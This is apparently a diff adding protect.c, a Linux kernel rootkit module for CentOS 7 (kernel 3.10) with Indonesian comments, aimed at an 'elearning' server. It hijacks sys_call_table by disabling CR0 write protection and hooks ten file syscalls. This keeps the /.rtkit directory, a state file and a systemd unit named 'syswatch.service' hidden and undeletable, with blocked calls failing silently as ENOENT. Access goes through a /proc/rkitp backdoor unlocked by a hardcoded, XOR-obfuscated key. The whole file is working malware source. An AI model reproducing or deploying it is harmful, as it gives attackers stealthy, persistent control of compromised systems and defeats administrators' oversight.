@@ -1,0 +1,392 @@
+/*
+ * protect.c - era kernel3.10 (elearning CentOS7): sys_call_table + CR0.WP
+ * + argumen individual + auth /proc/rkitp +4-lapis anti celah cd/traversal.
+ *
+ * Proteksi utk non-owner:
+ *  1. path absolut /.rtkit, /var/lib/rkit/state, syswatch.service (SEMUA mode open)
+ *  2. jebak traversal: path berisi ".." DAN ".rtkit"
+ *  3. pwd-check: CWD di dalam /.rtkit -> semua operasi diblokir
+ *  4. chdir: tolak cd ke dalam /.rtkit
+ *  5. symlink: tolak target menyebut ".rtkit"
+ * Auth: tulis "key <hex32>" ke /proc/rkitp -> PID + rantai parent.
+ * Mekanisme: tulis sys_call_table (kallsyms_lookup_name + CR0.WP);
+ * handler mengganti argumen path jadi "" -> syscall asli gagal ENOENT (stealth).
+ */
+#include <linux/module.h>
+#include <linux/kernel.h>
+#include <linux/string.h>
+#include <linux/errno.h>
+#include <linux/slab.h>
+#include <linux/sched.h>
+#include <linux/fs_struct.h>
+#include <linux/uaccess.h>
+#include <linux/kallsyms.h>
+#include <linux/proc_fs.h>
+#include <linux/namei.h>
+#include <linux/jiffies.h>
+#include <linux/fcntl.h>
+#include <asm/unistd.h>
+
+#include "kver.h"
+#include "l4x.h"
+
+#define PC_AUTH_MAX 8
+
+static unsigned long g_keyh;
+static struct proc_dir_entry *g_pauth;
+static struct dentry *g_rtd;
+static const char *pc_pfx[] = {
+	"/.rtkit",
+	"/var/lib/rkit/state",
+	"/etc/systemd/system/syswatch.service",
+	NULL
+};
+static struct {
+	pid_t pid;
+	unsigned long exp;
+} g_auth[PC_AUTH_MAX];
+
+/* orig pointer (diisi saat init) */
+static unsigned long o_unlink, o_unlinkat, o_rename, o_renameat;
+static unsigned long o_truncate, o_open, o_openat;
+static unsigned long o_chdir, o_symlink, o_symlinkat;
+
+static int pc_prot(const char *pn)
+{
+	int i;
+
+	if (!pn || !pn[0])
+		return 0;
+	for (i = 0; pc_pfx[i]; i++) {
+		int n = (int)strlen(pc_pfx[i]);
+		if (!strncmp(pn, pc_pfx[i], n) &&
+		    (pn[n] == '\0' || pn[n] == '/' || pn[n] == '.'))
+			return 1;
+	}
+	if (strstr(pn, ".rtkit"))
+		return 1;
+	return 0;
+}
+
+static unsigned long pc_fnv(const unsigned char *b, int n)
+{
+	unsigned long h = 1469598103934665603UL;
+	int i;
+
+	for (i = 0; i < n; i++) {
+		h ^= b[i];
+		h *= 1099511628211UL;
+	}
+	return h;
+}
+
+static void pc_auth_add(pid_t p)
+{
+	int i, old = 0;
+
+	for (i = 0; i < PC_AUTH_MAX; i++) {
+		if (g_auth[i].pid == p) {
+			g_auth[i].exp = jiffies + 60UL * 60 * HZ;
+			return;
+		}
+		if (time_before(g_auth[i].exp, g_auth[old].exp))
+			old = i;
+	}
+	for (i = 0; i < PC_AUTH_MAX; i++) {
+		if (!g_auth[i].pid || time_after(jiffies, g_auth[i].exp)) {
+			old = i;
+			break;
+		}
+	}
+	g_auth[old].pid = p;
+	g_auth[old].exp = jiffies + 60UL * 60 * HZ;
+}
+
+static int pc_pid_authed(pid_t tgid)
+{
+	int i;
+
+	for (i = 0; i < PC_AUTH_MAX; i++)
+		if (g_auth[i].pid == tgid && time_before(jiffies, g_auth[i].exp))
+			return 1;
+	return 0;
+}
+
+static int pc_owner(void)
+{
+	struct task_struct *t = current;
+	int hops = 0;
+
+	if (!t)
+		return 0;
+	while (t && hops++ < 40) {
+		if (pc_pid_authed(t->tgid))
+			return 1;
+		if (t->pid <= 1)
+			break;
+		t = t->real_parent;
+	}
+	return 0;
+}
+
+static int pc_pwd_in(void)
+{
+	struct dentry *p;
+
+	if (!g_rtd || !current->fs)
+		return 0;
+	for (p = current->fs->pwd.dentry; p; p = p->d_parent) {
+		if (p == g_rtd)
+			return 1;
+		if (p == p->d_parent)
+			break;
+	}
+	return 0;
+}
+
+/* blokir kalau (a) pwd di dalam rtkit, atau (b) path terlindungi + bukan owner */
+static int pc_block(const char __user *up)
+{
+	char b[256];
+
+	if (pc_pwd_in())
+		return 1;
+	if (!up)
+		return 0;
+	if (strncpy_from_user(b, up, sizeof(b)) <= 0)
+		return 0;
+	b[sizeof(b) - 1] = '\0';
+	if (pc_prot(b) && !pc_owner())
+		return 1;
+	return 0;
+}
+
+static ssize_t pc_auth_write(struct file *f, const char __user *ub,
+			     size_t cnt, loff_t *p)
+{
+	char b[64];
+	size_t n = cnt < 63 ? cnt : 63;
+
+	(void)f;
+	(void)p;
+	if (copy_from_user(b, ub, n))
+		return -EFAULT;
+	b[n] = '\0';
+	if (n && b[n - 1] == '\n')
+		b[--n] = '\0';
+	if (!strncmp(b, "key ", 4)) {
+		unsigned char pt[16];
+		int j, half = 0, cnt2 = 0;
+		unsigned char hi = 0;
+
+		for (j = 0; j < 32 && b[4 + j]; j++) {
+			unsigned char c = (unsigned char)b[4 + j], v;
+
+			if (c >= '0' && c <= '9')
+				v = c - '0';
+			else if (c >= 'a' && c <= 'f')
+				v = c - 'a' + 10;
+			else if (c >= 'A' && c <= 'F')
+				v = c - 'A' + 10;
+			else {
+				cnt2 = -1;
+				break;
+			}
+			if (!half) {
+				hi = (unsigned char)(v << 4);
+				half = 1;
+			} else {
+				pt[cnt2++] = (unsigned char)(hi | v);
+				half = 0;
+			}
+		}
+		if (cnt2 == 16 && pc_fnv(pt, 16) == g_keyh) {
+			pc_auth_add(current->tgid);
+			return (ssize_t)cnt;
+		}
+		return -EPERM;
+	}
+	return -EINVAL;
+}
+
+static const struct file_operations pc_fops = {
+	.owner = THIS_MODULE,
+	.write = pc_auth_write,
+};
+
+/* ---- handlers argumen individual (kernel <4.17) ----
+ * blokir = ganti argumen path jadi string kosong -> ENOENT (stealth) */
+#define BLOCK(u) do { if (pc_block(u)) (u) = (const char __user *)""; } while (0)
+
+static long h_unlink(const char __user *pn)
+{
+	BLOCK(pn);
+	return ((long (*)(const char __user *))o_unlink)(pn);
+}
+
+static long h_unlinkat(int d, const char __user *pn, int f)
+{
+	BLOCK(pn);
+	return ((long (*)(int, const char __user *, int))o_unlinkat)(d, pn, f);
+}
+
+static long h_rename(const char __user *a, const char __user *b)
+{
+	BLOCK(a);
+	BLOCK(b);
+	return ((long (*)(const char __user *, const char __user *))o_rename)(a, b);
+}
+
+static long h_renameat(int od, const char __user *a, int nd, const char __user *b)
+{
+	BLOCK(a);
+	BLOCK(b);
+	return ((long (*)(int, const char __user *, int,
+			  const char __user *))o_renameat)(od, a, nd, b);
+}
+
+static long h_truncate(const char __user *pn, loff_t l)
+{
+	BLOCK(pn);
+	return ((long (*)(const char __user *, loff_t))o_truncate)(pn, l);
+}
+
+static long h_open(const char __user *pn, int f, umode_t m)
+{
+	BLOCK(pn);
+	return ((long (*)(const char __user *, int, umode_t))o_open)(pn, f, m);
+}
+
+static long h_openat(int d, const char __user *pn, int f, umode_t m)
+{
+	BLOCK(pn);
+	return ((long (*)(int, const char __user *, int, umode_t))o_openat)
+		(d, pn, f, m);
+}
+
+static long h_chdir(const char __user *pn)
+{
+	BLOCK(pn);
+	return ((long (*)(const char __user *))o_chdir)(pn);
+}
+
+static long h_symlink(const char __user *tgt, const char __user *lnk)
+{
+	BLOCK(tgt);
+	return ((long (*)(const char __user *, const char __user *))o_symlink)(tgt, lnk);
+}
+
+static long h_symlinkat(const char __user *tgt, int d, const char __user *lnk)
+{
+	BLOCK(tgt);
+	return ((long (*)(const char __user *, int, const char __user *))o_symlinkat)
+		(tgt, d, lnk);
+}
+
+int l4x_protect_init(void)
+{
+	unsigned long addr, cr0;
+	unsigned long *t;
+
+	/* key XOR -> FNV */
+	{
+		static const unsigned char kx[16] = {
+			0x4f,0x98,0x1f,0xd7,0x07,0xd9,0x1c,0x2b,
+			0x61,0xda,0x56,0x42,0xc1,0x06,0x66,0x24
+		};
+		unsigned char pt[16];
+		int i;
+
+		for (i = 0; i < 16; i++)
+			pt[i] = (unsigned char)(kx[i] ^ (0xA5 + i * 13));
+		g_keyh = pc_fnv(pt, 16);
+	}
+
+	/* dentry /.rtkit utk pwd-check */
+	{
+		struct path rp;
+
+		if (kern_path("/.rtkit", 0, &rp) == 0) {
+			g_rtd = dget(rp.dentry);
+			path_put(&rp);
+		}
+	}
+
+	addr = kallsyms_lookup_name("sys_call_table");
+	if (!addr) {
+		pr_warn("pc: sys_call_table tak ditemukan\n");
+		return -ENOENT;
+	}
+	t = (unsigned long *)addr;
+
+	o_unlink    = t[__NR_unlink];
+	o_unlinkat  = t[__NR_unlinkat];
+	o_rename    = t[__NR_rename];
+	o_renameat  = t[__NR_renameat];
+	o_truncate  = t[__NR_truncate];
+	o_open      = t[__NR_open];
+	o_openat    = t[__NR_openat];
+	o_chdir     = t[__NR_chdir];
+	o_symlink   = t[__NR_symlink];
+	o_symlinkat = t[__NR_symlinkat];
+
+	if (!o_unlink || !o_open || !o_chdir) {
+		pr_warn("pc: entri sys_call_table tidak valid\n");
+		g_rtd = NULL;
+		return -ENOENT;
+	}
+
+	cr0 = read_cr0();
+	write_cr0(cr0 & ~0x10000UL);
+	t[__NR_unlink]    = (unsigned long)h_unlink;
+	t[__NR_unlinkat]  = (unsigned long)h_unlinkat;
+	t[__NR_rename]    = (unsigned long)h_rename;
+	t[__NR_renameat]  = (unsigned long)h_renameat;
+	t[__NR_truncate]  = (unsigned long)h_truncate;
+	t[__NR_open]      = (unsigned long)h_open;
+	t[__NR_openat]    = (unsigned long)h_openat;
+	t[__NR_chdir]     = (unsigned long)h_chdir;
+	t[__NR_symlink]   = (unsigned long)h_symlink;
+	t[__NR_symlinkat] = (unsigned long)h_symlinkat;
+	write_cr0(cr0);
+
+	g_pauth = proc_create("rkitp", 0200, NULL, &pc_fops);
+	if (!g_pauth)
+		pr_warn("pc: /proc/rkitp gagal dibuat\n");
+
+	pr_info("pc: protect aktif -10 syscall (4-lapis, era3.10)\n");
+	return 0;
+}
+
+void l4x_protect_exit(void)
+{
+	unsigned long cr0;
+
+	if (g_pauth) {
+		proc_remove(g_pauth);
+		g_pauth = NULL;
+	}
+	cr0 = read_cr0();
+	write_cr0(cr0 & ~0x10000UL);
+	{
+		unsigned long *t = (unsigned long *)kallsyms_lookup_name("sys_call_table");
+
+		if (t) {
+			t[__NR_unlink]    = o_unlink;
+			t[__NR_unlinkat]  = o_unlinkat;
+			t[__NR_rename]    = o_rename;
+			t[__NR_renameat]  = o_renameat;
+			t[__NR_truncate]  = o_truncate;
+			t[__NR_open]      = o_open;
+			t[__NR_openat]    = o_openat;
+			t[__NR_chdir]     = o_chdir;
+			t[__NR_symlink]   = o_symlink;
+			t[__NR_symlinkat] = o_symlinkat;
+		}
+	}
+	write_cr0(cr0);
+	if (g_rtd) {
+		dput(g_rtd);
+		g_rtd = NULL;
+	}
+}
